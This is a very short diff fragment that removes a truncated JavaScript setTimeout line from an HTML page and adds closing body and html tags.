-  setTimeout(functio
+</body>
+</html>
